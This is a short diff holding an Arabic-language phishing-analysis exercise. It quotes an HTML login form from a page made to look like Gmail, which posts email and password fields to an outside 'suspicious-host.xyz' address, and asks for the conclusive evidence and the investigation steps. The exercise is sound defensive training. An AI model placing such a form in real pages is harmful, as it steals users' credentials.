@@ -1,0 +1,5 @@
+من كود صفحة:
+<form action="https://data-collect.suspicious-host.xyz/c.php" method="POST">
+<input name="email"><input name="password" type="password">
+الصفحة شكلها Gmail بالظبط.
+1) إيه الدليل القاطع هنا؟ 2) اكتب الخطوات اللي تعملها لو لقيت ده في تحقيق.
